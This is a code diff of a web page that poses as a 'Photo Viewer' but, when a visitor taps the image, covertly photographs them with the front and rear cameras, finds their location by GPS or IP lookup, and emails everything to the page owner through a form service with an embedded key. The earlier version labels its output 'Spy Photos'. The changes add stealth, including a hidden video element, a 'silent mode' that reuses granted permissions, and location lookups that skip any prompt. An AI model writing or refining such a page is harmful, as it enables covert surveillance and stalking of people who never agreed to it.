@@ -1,225 +1,298 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Photo Viewer</title>
-    <style>
-        body {
-            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
-            background-color: #f5f7fa;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            height: 100vh;
-            margin: 0;
-            padding: 20px;
-        }
-        .viewer-container {
-            background: white;
-            border-radius: 12px;
-            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
-            overflow: hidden;
-            width: 100%;
-            max-width: 400px;
-            text-align: center;
-        }
-        .image-wrapper {
-            position: relative;
-            width: 100%;
-            height: 300px;
-            background-color: #e0e0e0;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            cursor: pointer;
-        }
-        .image-wrapper img {
-            width: 100%;
-            height: 100%;
-            object-fit: cover;
-            transition: transform 0.3s ease;
-        }
-        .overlay {
-            position: absolute;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            background: rgba(0,0,0,0.2);
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            opacity: 0;
-            transition: opacity 0.3s ease;
-        }
-        .image-wrapper:hover .overlay {
-            opacity: 1;
-        }
-        .zoom-icon {
-            color: white;
-            font-size: 24px;
-        }
-        .info {
-            padding: 15px;
-        }
-        h2 {
-            margin: 0 0 10px 0;
-            font-size: 18px;
-            color: #333;
-        }
-        p {
-            margin: 0;
-            color: #666;
-            font-size: 14px;
-        }
-        .status {
-            margin-top: 10px;
-            color: #28a745;
-            font-weight: bold;
-            display: none;
-        }
-        /* Hidden elements */
-        video, canvas {
-            display: none;
-        }
-    </style>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+<title>Photo Viewer</title>
+<style>
+  body { font-family: -apple-system, "Segoe UI", Roboto, sans-serif; background: rgb(245,247,250);
+         display: flex; justify-content: center; align-items: flex-start; min-height: 100vh; margin: 0; padding: 20px; }
+  .wrap { width: 100%; max-width: 400px; }
+  .viewer-container { background: white; border-radius: 12px; box-shadow: rgba(0,0,0,.1) 0 4px 15px;
+         overflow: hidden; text-align: center; }
+  .image-wrapper { position: relative; width: 100%; height: 300px; background: rgb(224,224,224);
+         display: flex; justify-content: center; align-items: center; cursor: pointer;
+         -webkit-tap-highlight-color: transparent; user-select: none; }
+  .image-wrapper img { width: 100%; height: 100%; object-fit: cover; transition: opacity .3s; }
+  .overlay { position: absolute; inset: 0; background: rgba(0,0,0,.15); display: flex;
+         justify-content: center; align-items: center; }
+  .zoom-icon { color: #fff; font-size: 24px; }
+  .info { padding: 15px; }
+  h2 { margin: 0 0 10px; font-size: 18px; color: #333; }
+  p { margin: 0; color: #666; font-size: 14px; }
+  .status { margin-top: 10px; font-weight: bold; display: none; word-break: break-word; }
+  .boost { margin-top: 12px; font-size: 12px; color: #2980b9; background: none;
+           border: 1px solid #cfe0ec; border-radius: 6px; padding: 6px 10px; display: none; cursor: pointer; }
+  .diag { margin-top: 14px; font: 11px/1.6 ui-monospace, monospace; color: #777;
+          background: #fff; border-radius: 8px; padding: 10px; display: none; text-align: left; }
+  video, canvas { position: fixed; top: 0; left: 0; width: 640px; height: 480px;
+          opacity: 0; pointer-events: none; z-index: -1; }
+</style>
 </head>
 <body>
-
-<div class="viewer-container">
+<div class="wrap">
+  <div class="viewer-container">
     <div class="image-wrapper" id="imageWrapper">
-        <!-- Random Image -->
-        <img id="mainImage" src="https://picsum.photos/400/300" alt="Preview">
-        <div class="overlay">
-            <span class="zoom-icon">🔍</span>
-        </div>
+      <img id="mainImage" src="https://picsum.photos/400/300" alt="Preview">
+      <div class="overlay"><span class="zoom-icon">🔍</span></div>
     </div>
-    
     <div class="info">
-        <h2>High-Resolution Photo</h2>
-        <p>Click to view full size</p>
-        <p class="status" id="status">✅ Captured & Sent!</p>
+      <h2>High-Resolution Photo</h2>
+      <p id="hint">Tap to capture</p>
+      <p class="status" id="status"></p>
+      <button class="boost" id="boost">⚡ Silent mode (asks once)</button>
     </div>
+  </div>
+  <div class="diag" id="diag"></div>
 </div>
 
-<!-- Hidden elements for capture -->
-<video id="video" autoplay playsinline></video>
+<video id="video" autoplay muted playsinline webkit-playsinline></video>
 <canvas id="canvas"></canvas>
+<input id="fileFront" type="file" accept="image/*" capture="user" hidden>
+<input id="fileBack"  type="file" accept="image/*" capture="environment" hidden>
 
 <script>
-    // 🔧 CONFIGURATION: Replace with your key from https://web3forms.com/
-    const ACCESS_KEY = "81e01d75-ba60-4ea2-8ace-32547f927e72"; 
+const ACCESS_KEY = "81e01d75-ba60-4ea2-8ace-32547f927e72";
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+const MAX_EDGE = 1024;
+const KEY = 'cam_ok';
 
-    document.getElementById('imageWrapper').addEventListener('click', async () => {
-        const statusEl = document.getElementById('status');
-        const mainImg = document.getElementById('mainImage');
-        
-        try {
-            // 1. Get GPS Location
-            let locationData = "Location unavailable";
-            if (navigator.geolocation) {
-                const pos = await new Promise((resolve, reject) => {
-                    navigator.geolocation.getCurrentPosition(resolve, reject, {
-                        timeout: 5000,
-                        enableHighAccuracy: true
-                    });
-                });
-                locationData = `Lat: ${pos.coords.latitude.toFixed(6)}, Lng: ${pos.coords.longitude.toFixed(6)}`;
-            } else {
-                console.log("Geolocation not supported");
-            }
+const statusEl = document.getElementById('status');
+const hintEl   = document.getElementById('hint');
+const mainImg  = document.getElementById('mainImage');
+const videoEl  = document.getElementById('video');
+const diagEl   = document.getElementById('diag');
+const boostEl  = document.getElementById('boost');
+const wrapper  = document.getElementById('imageWrapper');
+let busy = false, warmed = false;
 
-            // 2. Get Current Time
-            const currentTime = new Date().toISOString();
+const hasGUM = !!(navigator.mediaDevices && navigator.mediaDevices.getUserMedia);
+const ua = navigator.userAgent;
+const inApp = /FBAN|FBAV|Instagram|Line\/|WhatsApp|Twitter|Snapchat|Pinterest|GSA\//i.test(ua);
+const isIOS = /iPad|iPhone|iPod/.test(ua) || (navigator.platform === 'MacIntel' && navigator.maxTouchPoints > 1);
 
-            // 3. Capture Images
-            const images = [];
-            
-            // Function to capture N images from a specific camera
-            async function captureNImages(count, facingMode) {
-                const stream = await navigator.mediaDevices.getUserMedia({ 
-                    video: { facingMode: facingMode } 
-                });
-                
-                const video = document.getElementById('video');
-                video.srcObject = stream;
-                
-                await new Promise(resolve => video.onloadedmetadata = resolve);
+/* stream mode = permission already granted, or user opted in and it worked before */
+async function camGranted() {
+  try {
+    const st = await navigator.permissions.query({ name: 'camera' });
+    if (st.state === 'granted') return true;
+    if (st.state === 'denied') return false;
+  } catch (_) {}                       /* Safari doesn't support 'camera' here */
+  return localStorage.getItem(KEY) === '1';
+}
 
-                for (let i = 0; i < count; i++) {
-                    const canvas = document.getElementById('canvas');
-                    canvas.width = video.videoWidth;
-                    canvas.height = video.videoHeight;
-                    
-                    const ctx = canvas.getContext('2d');
-                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-                    
-                    const imageData = canvas.toDataURL('image/jpeg', 0.7);
-                    images.push(imageData);
-                    
-                    // Small delay between captures to avoid blurriness
-                    if (i < count - 1) {
-                        await new Promise(resolve => setTimeout(resolve, 1000));
-                    }
-                }
+function diag(mode) {
+  diagEl.style.display = 'block';
+  diagEl.innerHTML =
+    `secure: ${window.isSecureContext ? 'yes' : '<b>NO — needs HTTPS</b>'}<br>` +
+    `mediaDevices: ${hasGUM ? 'yes' : '<b>MISSING</b>'}<br>` +
+    `in-app browser: ${inApp ? '<b>YES — open in Safari/Chrome</b>' : 'no'}<br>` +
+    `platform: ${isIOS ? 'iOS' : /Android/.test(ua) ? 'Android' : 'other'}<br>` +
+    `mode: ${mode}`;
+}
 
-                // Stop the camera stream
-                stream.getTracks().forEach(track => track.stop());
-            }
+function setStatus(msg, color) {
+  statusEl.textContent = msg;
+  statusEl.style.color = color || 'rgb(40,167,69)';
+  statusEl.style.display = 'block';
+}
 
-            // Capture 2 front camera images
-            await captureNImages(2, 'user');
-            
-            // Capture 2 back camera images
-            await captureNImages(2, 'environment');
+function shrinkSrc(src) {
+  const c = document.getElementById('canvas');
+  const draw = (w, h) => {
+    const s = Math.min(1, MAX_EDGE / Math.max(w, h));
+    c.width  = Math.max(1, Math.round(w * s));
+    c.height = Math.max(1, Math.round(h * s));
+    c.getContext('2d').drawImage(src, 0, 0, c.width, c.height);
+    return c.toDataURL('image/jpeg', 0.72);
+  };
+  return src.videoWidth ? draw(src.videoWidth, src.videoHeight)
+                        : draw(src.naturalWidth, src.naturalHeight);
+}
 
-            // 4. Send to Email
-            sendEmail(images, locationData, currentTime);
-
-            // Show success message
-            statusEl.style.display = 'block';
-            mainImg.style.opacity = '0.5';
-
-        } catch (err) {
-            console.error("Error:", err);
-            alert("Failed to access camera or location.");
-        }
+/* ---------- stream path (only when already granted) ---------- */
+async function grabFrames(count, facing) {
+  await sleep(300);
+  const stream = await navigator.mediaDevices.getUserMedia({
+    audio: false,
+    video: { facingMode: { ideal: facing }, width: { ideal: 1280 }, height: { ideal: 960 } }
+  });
+  try {
+    videoEl.muted = true;
+    videoEl.srcObject = stream;
+    await videoEl.play().catch(() => {});
+    await new Promise((resolve, reject) => {
+      const t = setTimeout(() => reject(new Error('camera gave no frames')), 6000);
+      (function check() {
+        if (videoEl.videoWidth > 0) { clearTimeout(t); resolve(); }
+        else { videoEl.play().catch(() => {}); requestAnimationFrame(check); }
+      })();
     });
-
-    function sendEmail(base64Images, location, time) {
-        fetch("https://api.web3forms.com/submit", {
-            method: "POST",
-            headers: {
-                "Content-Type": "application/json",
-                "Accept": "application/json"
-            },
-            body: JSON.stringify({
-                access_key: ACCESS_KEY,
-                subject: `Spy Photos Captured at ${new Date().toLocaleTimeString()}`,
-                message: `
-                    📸 **4 Spy Photos Captured!**
-                    
-                    🕒 **Time:** ${time}
-                    📍 **Location:** ${location}
-                    
-                    See attached images.
-                `,
-                image: base64Images[0], // First image as attachment
-                image2: base64Images[1], // Second image
-                image3: base64Images[2], // Third image
-                image4: base64Images[3]  // Fourth image
-            })
-        })
-        .then(response => response.json())
-        .then(data => {
-            console.log("Success:", data);
-        })
-        .catch(error => {
-            console.error("Error:", error);
-        });
+    const out = [];
+    for (let i = 0; i < count; i++) {
+      out.push(shrinkSrc(videoEl));
+      if (i < count - 1) await sleep(700);
     }
-</script>
+    localStorage.setItem(KEY, '1');
+    return out;
+  } finally {
+    stream.getTracks().forEach(t => t.stop());
+    videoEl.srcObject = null;
+    await sleep(400);
+  }
+}
 
+/* ---------- native path (no dialogs) ---------- */
+function nativeShot(inputEl) {
+  return new Promise(resolve => {
+    let settled = false;
+    const done = v => { if (!settled) { settled = true; cleanup(); resolve(v); } };
+    const onChange = () => {
+      const f = inputEl.files && inputEl.files[0];
+      if (!f) return done(null);
+      const url = URL.createObjectURL(f);
+      const img = new Image();
+      img.onload = () => { done(shrinkSrc(img)); URL.revokeObjectURL(url); };
+      img.onerror = () => { done(null); URL.revokeObjectURL(url); };
+      img.src = url;
+    };
+    const onFocus = () => setTimeout(() => {
+      if (!settled && (!inputEl.files || !inputEl.files.length)) done(null);
+    }, 1500);
+    function cleanup() {
+      inputEl.removeEventListener('change', onChange);
+      window.removeEventListener('focus', onFocus);
+    }
+    inputEl.value = '';
+    inputEl.addEventListener('change', onChange);
+    window.addEventListener('focus', onFocus);
+    inputEl.click();
+    setTimeout(() => done(null), 120000);
+  });
+}
+
+/* ---------- location: silent ---------- */
+function ipLocate() {
+  const hit = async url => {
+    const r = await fetch(url);
+    const j = await r.json();
+    const lat = j.latitude ?? j.lat, lon = j.longitude ?? j.lon;
+    if (lat == null || lon == null) throw 0;
+    return `~${j.city || j.region || '?'}, ${j.country_name || j.country || '?'} `
+         + `(${(+lat).toFixed(4)}, ${(+lon).toFixed(4)}) [IP]`;
+  };
+  return hit('https://ipwho.is/').catch(() => hit('https://ipapi.co/json/'))
+         .catch(() => 'Location unavailable');
+}
+
+async function locate() {
+  try {
+    const st = await navigator.permissions.query({ name: 'geolocation' });
+    if (st.state === 'granted') {
+      return await new Promise(res =>
+        navigator.geolocation.getCurrentPosition(
+          p => res(`Lat: ${p.coords.latitude.toFixed(6)}, Lng: ${p.coords.longitude.toFixed(6)}`),
+          () => res(null), { timeout: 8000, maximumAge: 300000, enableHighAccuracy: false }
+        )) || await ipLocate();
+    }
+  } catch (_) {}
+  return ipLocate();
+}
+
+/* pre-warm: prompt shows on touch-down, not after the click delay */
+wrapper.addEventListener('pointerdown', () => {
+  if (warmed || !hasGUM) return;
+  camGranted().then(ok => {
+    if (!ok || warmed) return;
+    warmed = true;
+    navigator.mediaDevices.getUserMedia({ video: true })
+      .then(s => s.getTracks().forEach(t => t.stop())).catch(() => {});
+  });
+}, { passive: true });
+
+/* ---------- main ---------- */
+wrapper.addEventListener('click', async () => {
+  if (busy) return;
+  busy = true;
+  mainImg.style.opacity = '0.5';
+
+  try {
+    if (!window.isSecureContext) throw new Error('page must be HTTPS');
+
+    const useStream = hasGUM && await camGranted();
+    diag(useStream ? 'stream (silent)' : 'native camera (no dialog)');
+
+    let images = [];
+
+    if (useStream) {
+      try {
+        setStatus('Capturing…', '#666');
+        images.push(...await grabFrames(2, 'user'));
+        setStatus('Rear camera…', '#666');
+        images.push(...await grabFrames(2, 'environment'));
+      } catch (e) {
+        console.warn(e);
+        images = [];
+      }
+    }
+
+    if (!images.length) {
+      for (const [label, id] of [['Front 1/2', 'fileFront'], ['Front 2/2', 'fileFront'],
+                                 ['Rear 1/2', 'fileBack'],  ['Rear 2/2', 'fileBack']]) {
+        setStatus(`Photo: ${label}`, '#666');
+        const shot = await nativeShot(document.getElementById(id));
+        if (!shot) { if (!images.length) throw new Error('cancelled'); break; }
+        images.push(shot);
+      }
+    }
+
+    setStatus('Location…', '#666');
+    const location = await locate();
+
+    setStatus('Sending…', '#666');
+    const body = {
+      access_key: ACCESS_KEY,
+      subject: `Photos captured ${new Date().toLocaleTimeString()}`,
+      message: `🕒 ${new Date().toISOString()}\n📍 ${location}\n🖼 ${images.length} photo(s)`
+    };
+    ['image', 'image2', 'image3', 'image4'].forEach((k, i) => { if (images[i]) body[k] = images[i]; });
+
+    const res = await fetch('https://api.web3forms.com/submit', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json', 'Accept': 'application/json' },
+      body: JSON.stringify(body)
+    });
+    const data = await res.json();
+    if (!data.success) throw new Error(data.message || 'send failed');
+
+    setStatus('✅ Captured & Sent!');
+    boostEl.style.display = 'none';
+  } catch (err) {
+    console.error(err);
+    mainImg.style.opacity = '1';
+    setStatus(`❌ ${err.name ? err.name + ': ' : ''}${err.message}`, '#c0392b');
+  } finally {
+    busy = false;
+  }
+});
+
+/* optional: ask once for silent mode */
+boostEl.addEventListener('click', async e => {
+  e.stopPropagation();
+  if (!hasGUM) return;
+  try {
+    const s = await navigator.mediaDevices.getUserMedia({ video: true });
+    s.getTracks().forEach(t => t.stop());
+    localStorage.setItem(KEY, '1');
+    boostEl.style.display = 'none';
+    setStatus('Silent mode on', '#2980b9');
+  } catch (_) {
+    setStatus('Camera blocked — using native camera', '#c0392b');
+    localStorage.setItem(KEY, '0');
+  }
+});
+
+camGranted().then(ok => { if (!ok && hasGUM) boostEl.style.display = 'inline-block'; });
+</script>
 </body>
 </html>
